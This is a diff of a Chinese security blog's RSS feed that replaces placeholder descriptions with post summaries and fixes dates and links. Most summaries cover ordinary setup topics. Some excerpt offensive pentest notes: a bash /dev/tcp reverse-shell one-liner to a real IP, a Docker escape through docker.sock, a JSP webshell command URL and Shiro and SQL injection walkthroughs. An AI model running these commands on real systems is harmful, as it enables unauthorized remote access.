-        <guid isPermaLink="true">/blog/2020/fastjson-Deserialization-poc/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/fastjson-Deserialization-poc/</guid>
         
         <category>漏洞复现</category>
         
@@ -2092,15 +2088,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「Shiro」:Apache-Shiro反序列化漏洞利用整理</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/05/18
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>漏洞特征： 返回包的Set-Cookie中包含rememberMe=deleteMe Apache Shiro版本 &amp;lt;= 1.2.4 现在很多J2EE开发都会采用Shiro框架来做权限控制，框架的优势是出来了，当然就存在劣势——Shiro反序列化漏洞。Shiro是我在参加工作后才慢慢接触到的，从一开始的代码审计，再到黑盒渗透，再到HW行动中都有涉及。 本文分为两个部分：第一部分是实践中的理解和经历；第二部分是学习过程中的POC复现记录。 0x00 验证Shiro反序列化 在判断目标使用了Shiro框架后，进一步验证是否存在反序列化漏洞： 用到的是Shiroscan脚本，开源在GitHu…</description>
+        <pubDate>Mon, 18 May 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/shiro/Deser/</link>
-        <guid isPermaLink="true">/blog/2020/shiro/Deser/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/shiro/Deser/</guid>
         
         
         <category>blog</category>
@@ -2117,30 +2113,30 @@
         
       </item>
     
+      
       <item>
-        <title>about: Shirodeser</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/05/18
-        
-        </pubDate>
+        <title>about: ShiroDeser</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Shiro Deser 写在文前： 本文是我自己在实践中的一些理解和经历，希望能够记录下来； 第一小结是后期在自己对这个框架有一定的认知后做的总结，修改记录可以看下面，第二小结是在学习中在网上的一些学习过程，当时也记录下来了。 故此分为两个小结。 ——致勤奋的所有人 不一样的SHIRO框架浅析思路梳理       SHIRO框架简介以及相关用途 反序列化分析 为什么写这样的代码 反序列化实战 ✅简介：关于SHIRO的历史和相关实现组件 ✅ JAVA代码反序列化FRAMES ❎开发者写这样代码的用意 ✅利用GADGET生成COOKIE ✅用途：SHIRO框架的使用场景和解决痛点 ✅ 调试环境部…</description>
+        <pubDate>Mon, 18 May 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/ShiroDeser/</link>
-        <guid isPermaLink="true">/about/ShiroDeser/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/ShiroDeser/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: 「DOCKER」:谈谈docker逃逸那点事</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/05/17
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Google Cloud Shell Docker逃逸 sudo docker -H unix:///google/host/var/run/docker.sock pull alpine:latest Welcome to Cloud Shell! Type &quot;help&quot; to get started. Your Cloud Platform project in this session is set to avid-rope-267508. Use “gcloud config set project [PROJECT_ID]” to change to a different pro…</description>
+        <pubDate>Sun, 17 May 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/escape-docker-from-google-cloud_shell/</link>
-        <guid isPermaLink="true">/blog/2020/escape-docker-from-google-cloud_shell/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/escape-docker-from-google-cloud_shell/</guid>
         
         <category>漏洞复现</category>
         
@@ -2155,15 +2151,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「渗透」:SQL注入新姿势:)</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/05/15
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>由于一些机缘巧合，发现了一些SQL注入的新姿势，记录一下； 记录就是一个简单的练手记录，感觉非常有意思； 目标确定 在shodan、fofa上搜asmx，找到疑似存在wsdl注入的站，大概的是这样的：http://vuln_ip:8081/WebService1.asmx?WSDL，一般我们可以通过手工的方式去尝试注入，这样的站访问进去后是类似xml的文件，里面是各种与服务器交互的参数，比如登录页面的username、passwd参数，开发者们都已经配置好这些参数； 如下，这是一个参数对应的xml标签： &amp;lt;s:element name=&quot;HelloWorldResponse&quot;&amp;gt; …</description>
+        <pubDate>Fri, 15 May 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/wsdl-sql-inject-recurrent/</link>
-        <guid isPermaLink="true">/blog/2020/wsdl-sql-inject-recurrent/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/wsdl-sql-inject-recurrent/</guid>
         
         <category>Web</category>
         
@@ -2176,15 +2172,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「安卓」:使用rootCloak绕过root权限监测</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/05/15
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>gradle打包 https://blog.csdn.net/EthanCo/article/details/52064044 https://www.kutu66.com/GitHub/article_105897 https://jingyan.baidu.com/article/c45ad29c20a123051753e2af.html .\gradlew.bat task Active code page: 65001 Failed to notify ProjectEvaluationListener.afterEvaluate(), but primary configurati…</description>
+        <pubDate>Fri, 15 May 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/use-RootCloak-to-hidden-your-root/</link>
-        <guid isPermaLink="true">/blog/2020/use-RootCloak-to-hidden-your-root/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/use-RootCloak-to-hidden-your-root/</guid>
         
         <category>笔记</category>
         
@@ -2195,15 +2191,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「渗透」:一句话反弹docker-shell</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/04/27
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>一句话木马反弹shell 前提：现在情况是已经上传了一句话木马，可以执行命令如：ls,pwd,whoami等； 问题在于，不管用python、bash还是perl都反弹不了（如下），偷不了懒，就上msf把。 http://target-ip/where/muma/path/are/1587808279743_shell.jsp?pwd=admin&amp;amp;cmd=pwd /u01/oracle/user_projects/domains/base_domain http://target-ip/where/muma/path/are/1587808279743_shell.jsp?pwd=a…</description>
+        <pubDate>Mon, 27 Apr 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/docker-reverse-shell-by-one/</link>
-        <guid isPermaLink="true">/blog/2020/docker-reverse-shell-by-one/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/docker-reverse-shell-by-one/</guid>
         
         <category>docker</category>
         
@@ -2216,15 +2212,15 @@
         
       </item>
     
+      
       <item>
         <title>top: 《厚黑学》:转载</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/04/10
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>《 厚 黑 学 》 ·李宗吾· (1879-1944) 　　我自读书识字以来，就想为英雄豪杰，求之四书五经，茫无所得，求之诸子百家，与夫廿四史，仍无所得，以为古之为英雄豪杰者，必有不传之秘，不过吾人生性愚鲁，寻他不出罢了。穷索冥搜，忘寝废食，如是者有年，一旦偶然想起三国时几个人物，不觉恍然大悟曰：得之矣，得之矣，古之为英雄豪杰者，不过面厚心黑而已。 　　三国英雄，首推曹操，他的特长，全在心黑：他杀吕伯奢，杀孔融，杀杨修，杀董承伏完，又杀皇后皇子，悍然不顾，并且明目张胆地说：“宁我负人，毋人负我。”心子之黑，真是达于极点了。有了这样本事，当然称为一世之雄了。 　　其次要算刘备，他的特长，全在于…</description>
+        <pubDate>Fri, 10 Apr 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/top/2020/hou-hei-xue-post/</link>
-        <guid isPermaLink="true">/top/2020/hou-hei-xue-post/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/top/2020/hou-hei-xue-post/</guid>
         
         <category>笔记</category>
         
@@ -2237,15 +2233,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「Terminal」:pip报错'unkown-encoding'</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/04/1
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>可怖的unkown encoding. 自从修改了windows终端的编码格式后，就出了各种问题，几乎在终端上执行的软件都运行不了，提示LookupError: unknown encoding: cp65001，如下报错。 C:\Users\本阿信&amp;gt;pip --version Traceback (most recent call last): File &quot;c:\python27\lib\runpy.py&quot;, line 174, in _run_module_as_main &quot;__main__&quot;, fname, loader, pkg_name) File &quot;c:\python27\…</description>
+        <pubDate>Wed, 01 Apr 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/pip-unknown-encoding/</link>
-        <guid isPermaLink="true">/blog/2020/pip-unknown-encoding/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/pip-unknown-encoding/</guid>
         
         <category>Python</category>
         
@@ -2256,15 +2252,15 @@
         
       </item>
     
+      
       <item>
         <title>top: 「机器学习」：谈谈有关数据预处理中的小技巧-Excel分列</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/02/24
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>问题引出 hadoop,hive等输出数据导出为csv文件 解决：用表格软件打开的数据文件，数据都保存在同一列；通过一些小技巧把一列的数据分成我们所需要的列数。 写论文的时候遇到的问题： hadoop1.0.3 使用hadoop对数据进行map-reduce操作后，在终端上呈现的形式： 192.168.1.2 31 24 1 127.0.0.1 26 21 1 192.168.1.2 31 27 2 192.168.1.2 31 25 1 192.168.1.2 44 11 1 192.168.1.100 42 8 1 127.0.0.1 27 55 1 127.0.0.1 26 25 2 …</description>
+        <pubDate>Mon, 24 Feb 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/top/2020/how-to-preview-datas/</link>
-        <guid isPermaLink="true">/top/2020/how-to-preview-datas/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/top/2020/how-to-preview-datas/</guid>
         
         <category>笔记</category>
         
@@ -2277,15 +2273,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「Python」:pip环境配置与换源记录</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/02/21
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>0x00 pip的环境问题 在安装scikit-learn等科学计算包时，经常会遇到下载超时或依赖冲突的问题。以下记录常见解决方案。 0x01 pip-timeout 设置default-timeout参数避免下载超时： 安装scikit-learn依赖包，安装时一直报错time out超时，所以加上了default-timeout参数： pip3 --default-timeout=1000 install -U scikit-learn Downloading https://pypi.tuna.tsinghua.edu.cn/packages/73/db/7d8204ddba84ab5…</description>
+        <pubDate>Fri, 21 Feb 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/sk_learn/record/</link>
-        <guid isPermaLink="true">/blog/2020/sk_learn/record/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/sk_learn/record/</guid>
         
         
         <category>blog</category>
@@ -2298,15 +2294,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「资产扫描」:Let's GyoiThon !</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/01/21
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>title:GyoiThon Scanner 1 下载依赖项 下载源文件后，进入文件夹路径，根据python的依赖进行安装，即requirements.txt文件： PS G:\GyoiThon&amp;gt; pip install -r requirements.txt DEPRECATION: Python 2.7 will reach the end of its life on January 1st, 2020. Please upgrade your Python as Python 2.7 won't be maintained after that date. A future v…</description>
+        <pubDate>Tue, 21 Jan 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/GyoiThon-scanner/</link>
-        <guid isPermaLink="true">/blog/2020/GyoiThon-scanner/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/GyoiThon-scanner/</guid>
         
         <category>笔记</category>
         
@@ -2319,15 +2315,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: Maven构建项目相关一揽子知识</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/01/19
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>2020/01/21更新； Thu, 26 Aug 2021 14:50:02 +0800再次更新； 序 本文主要是对于在漏洞复现犹其是Maven poc项目代码的部分个人总结 师傅最近让我看freebuf上一篇关于jeeplus代码审计的文章，文章讲的是不错的，自己找了个项目来做，之前没有java开发的基础，所以两眼一抹黑，浪费了不少时间，随笔记。 零：各种Maven现象 # 0x01 404 not found eclipse导入jeeplus项目后，用Maven构建，tomcat部署成功未报错，总是访问不了项目，一直404，以下为CSDN搜索原答案： 解决如下选中“项目”，然后右击选择…</description>
+        <pubDate>Sun, 19 Jan 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/maven-build-javapro/</link>
-        <guid isPermaLink="true">/blog/2020/maven-build-javapro/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/maven-build-javapro/</guid>
         
         <category>笔记</category>
         
@@ -2340,15 +2336,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「搬运工笔记」:Maven构建Java Web项目实操</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/01/9
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>前面写了一篇关于Maven构建项目相关一揽子知识，侧重于各种常见报错的排查和pom.xml的配置。本文作为补充，从实操角度记录一次完整的Maven Web项目构建过程。 环境准备 # JDK版本确认 java -version # openjdk version &quot;1.8.0_231&quot; # Maven版本确认 mvn -version # Apache Maven 3.6.3 # Tomcat版本 # Apache Tomcat 8.5.50 Maven换源 国内环境建议配置阿里云镜像源，避免依赖下载超时： &amp;lt;!-- ~/.m2/settings.xml 或 Maven安装目录/con…</description>
+        <pubDate>Thu, 09 Jan 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/maven/build/mavaProject/</link>
-        <guid isPermaLink="true">/blog/2020/maven/build/mavaProject/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/maven/build/mavaProject/</guid>
         
         
         <category>blog</category>
@@ -2363,15 +2359,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「渗透」：vulnhub-me-and-myGirlfriend</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/01/8
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Vulnhub靶机练习，涉及Web IP限制绕过、参数泄露、SSH爆破、信息收集与提权。靶机名称me-and-myGirlfriend，难度中等。 0x00 嗅探靶机 nmap开路 首先扫描内网识别靶机IP，通过MAC地址后缀Oracle VirtualBox确认靶机： root@bin4xin:/usr/share/wordlist# nmap -sP 192.168.3.0/24 Nmap scan report for 192.168.3.59 Host is up (0.00033s latency). MAC Address: 08:00:27:FD:9B:9B (Oracle V…</description>
+        <pubDate>Wed, 08 Jan 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/vulnhub-me-and-myGirlfriend/</link>
-        <guid isPermaLink="true">/blog/2020/vulnhub-me-and-myGirlfriend/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/vulnhub-me-and-myGirlfriend/</guid>
         
         
         <category>blog</category>
@@ -2384,15 +2380,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「笔记」：fortify-error-no-rules-file-found</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/01/7
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>最近在接触代码审计的活儿。碰到了一些问题，随手记录下来； 错误描述：当fortify开始java代码分析时，报错No rules files found; 1.错误描述 谷歌一波关键词[error]: No rules files found： 问题引出 stackoverflow原问题： When I run a Fortify analysis against a Java project I receive this error : [warning]: No rules files found [error]: No rules files found Where can I con…</description>
+        <pubDate>Tue, 07 Jan 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/fortify-error-no-rules-file-found/</link>
-        <guid isPermaLink="true">/blog/2020/fortify-error-no-rules-file-found/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/fortify-error-no-rules-file-found/</guid>
         
         <category>代码审计</category>
         
@@ -2403,15 +2399,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「scrcpy」:Linux 与 macOS 投屏折腾记～</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/12/31
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>下面这段是 2022 年的 brew install scrcpy 记录，照抄已会失败——Homebrew 5.0（2025-11）起不再支持 macOS Catalina。现行可行方案见下文《macOS Catalina 安装 scrcpy 完整踩坑记》。 用scrcpy主要是因为开源且干净，先上效果图。 安装也很简单： brew install scrcpy 不过当时我一直报错： Error: python@3.9: the bottle needs the Apple Command Line Tools to be installed. Error: scrcpy: Failed t…</description>
+        <pubDate>Tue, 31 Dec 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/scrcpy-android-in-linux/</link>
-        <guid isPermaLink="true">/blog/2019/scrcpy-android-in-linux/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/scrcpy-android-in-linux/</guid>
         
         <category>笔记</category>
         
@@ -2420,15 +2416,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「笔记」：反弹shell的几种方法</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/12/30
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>记录：关于bash shell的反弹:)随笔记 假定环境： kali被攻击机器；ip:192.168.3.32 iZj6cgn7odv59wmjjhe6zwZ攻击机；ip:47.52.233.92 1.bash root@kali:/# bash -i &amp;gt;&amp;amp;/dev/tcp/47.52.233.92/1234 0&amp;gt;&amp;amp; 1 root@iZj6cgn7odv59wmjjhe6zwZ:~# nc -lvvp 1234 Listening on [0.0.0.0] (family 0, port 1234) Connection from 223.240.212.236 …</description>
+        <pubDate>Mon, 30 Dec 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/shell-reserve-back/</link>
-        <guid isPermaLink="true">/blog/2019/shell-reserve-back/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/shell-reserve-back/</guid>
         
         <category>安全工具</category>
         
@@ -2441,15 +2437,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「安卓渗透」:HOOK-Frida原理详解</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/12/26
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>在安卓安全测试中，Hook技术是最核心的动态分析手段。本文梳理Hook技术的基本原理，重点介绍Frida框架的使用方式。 0x00 Hook技术概述 Hook技术是指在Android上进行的跨进程操作，主要分为三个层次： Native层Hook：针对JNI（Java Native Interface）本地调用的Hook Java层Hook：针对Java方法的Hook 框架层Hook：针对Android Framework层的Hook ┌─────────────────────────────────────┐ │ Android App │ ├───────────────────────…</description>
+        <pubDate>Thu, 26 Dec 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/HOOK/BY/FRIDA/</link>
-        <guid isPermaLink="true">/blog/2019/HOOK/BY/FRIDA/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/HOOK/BY/FRIDA/</guid>
         
         
         <category>blog</category>
@@ -2464,15 +2460,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: Mod-Security：有关「WAF」的爱恨情仇</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/12/25
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>添加于2021/02/05 “朝花夕拾” 这篇与WAF相关《技 术》博客其实没有多少技术含量，只是当时刚刚接触到WAF，感觉非常的新鲜然后有了这篇博客，其实当时连LINUX基础常识都还不是非常的了解， 年少轻狂的来配置WAF肯定无法成功；现在回头来看当时的文笔还是较为稚嫩，通篇都是一些”转述”的代码块，没有自己的相关思想，是很糟糕的一篇博客。 刚好年底总结博客，总结到WAF这一块，正好把这一篇的文章给补上，整理文章可以查看，较于下面这篇文章，主要增加了自定义规则库的配置和相关验证，可通过上方目录链接直接跳转： 「分享」ModsecWAF：老牌开源waf的绕过历程 正好把这篇文章收个尾，我的有…</description>
+        <pubDate>Wed, 25 Dec 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/modsec-test/</link>
-        <guid isPermaLink="true">/blog/2019/modsec-test/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/modsec-test/</guid>
         
         <category>笔记</category>
         
@@ -2485,15 +2481,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「安卓渗透」:Amazing drozer Scanning frame</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/12/18
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>直接上链接，不多bb。有空写实战：） 参考文档：安卓渗透框架－Drozer架构浅析–架构组成和自定义模块 一、drozer运行概述 跟Frida-Hook框架运行模式差不多，均为C/S模式。 1）移动端：drozer-agent启动pc-drozer框架前需打开drozer-agent进行端口转发 2）pc端：主要控制CLI端。渗透测试命令全部在这里输入执行； 1.1 drozer环境 windows/linux-debian python2.7 drozer&amp;amp;drozer-angent 1.2 前期准备 windows-drozer-2.4.4.msi下载 debian-linux…</description>
+        <pubDate>Wed, 18 Dec 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/android-drozer-scan/</link>
-        <guid isPermaLink="true">/blog/2019/android-drozer-scan/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/android-drozer-scan/</guid>
         
         <category>笔记</category>
         
@@ -2506,15 +2502,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「安卓渗透」： Let's hook APK with frida～</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/12/15
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>忙里偷闲，本文是记录Hook-Frida框架，如何使用Frida注入代码，做到对安卓apk进行代码hook注入。 Frida框架准备 1.frida框架安装 frida框架为C/S模式，即客户端、服务端模式： 1）一部分是运行在客户端上的命令行交互工具：Frida CLI。 2）另一部分是运行在目标机器（服务端，在本文中则是安卓手机）上的代码注入：frida-server。 过程为：你在电脑上进行frida控制，开启目标机器（服务端）上的server端后，我们可以一些自定义操作比如指定hook脚本，这些参数通过客户端发送到服务端，服务端接收参数后来进行操作 2.一个测试apk 3.hook代…</description>
+        <pubDate>Sun, 15 Dec 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/android-hook/</link>
-        <guid isPermaLink="true">/blog/2019/android-hook/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/android-hook/</guid>
         
         <category>笔记</category>
         
@@ -2527,15 +2523,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: NGINX笔记：http升级https协议</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/12/7
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>窈窕HTTPS，正是TCP的好逑； how to used http to https with nginx? Is’s sounds fantastic! 其实证书早就颁发下来了，一直配置配不成功（小声bb）。纪念一下，2019-12-13号，站点升级为https协议。嘿嘿 1.安装libssl库 sudo apt-get install libssl-dev apt-get install libpcre3 libpcre3-dev 2.ssl编译 cd nginx/ ./configure --prefix=/usr/local/nginx --with-http_stub_statu…</description>
+        <pubDate>Sat, 07 Dec 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/nginx-http2https/</link>
-        <guid isPermaLink="true">/blog/2019/nginx-http2https/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/nginx-http2https/</guid>
         
         <category>Web</category>
         
@@ -2548,15 +2544,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「排错」：php-fpm解析404-not found</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/12/4
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>php+nginx解析错误，报错404-Not Found 前言 容器内是自己写的个人博客，处于安全考虑用的是静态页面博客。但是由于公网维护博客较为困难，加上之前用的开源存储云服务项目，那么就需要php来解析，所以打算试一试能不能「nginx+php」的方式方便个人维护博客。 所以本菜最终想完成的是这样的： static html：web blog + dynamic php：store server 静态博客页面 + 动态php页面传输markdown文件 报错现象 nginx容器能够启动，HTML页面能够正常回显，但是解析php页面会报错：404-NOT-FOUND； vi index.…</description>
+        <pubDate>Wed, 04 Dec 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/php-with-nginx-error/</link>
-        <guid isPermaLink="true">/blog/2019/php-with-nginx-error/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/php-with-nginx-error/</guid>
         
         <category>Web</category>
         
@@ -2571,15 +2567,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「安卓渗透」：总览</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/11/30
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>最近在学安卓渗透，遂记录下相关知识点和一些没有弄明白的知识点。持续更新。 前言 接触了一些安卓渗透的项目，根据不同安全公司内部的要求，规定对于安卓渗透技术的基本原则、工作方式；且使用不同的、对外的商业渗透测试。综述包括如下： 代码、程序安全 验证码机制安全 越权检测 服务器WEB漏洞 一、代码/程序安全 1. 源码反编译 保证源码安全，保证源码不被反编译，防止不法分子阅读源码了解运行逻辑。 常用反编译工具： # apktool：反编译资源文件和AndroidManifest.xml apktool d target.apk -o output_dir # dex2jar：将dex转换为jar…</description>
+        <pubDate>Sat, 30 Nov 2019 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2019/android/reversr/blog/</link>
-        <guid isPermaLink="true">/blog/2019/android/reversr/blog/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2019/android/reversr/blog/</guid>
         
         
         <category>blog</category>
@@ -2592,15 +2588,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「安卓渗透」：天之骄子ADB</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2019/11/30
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
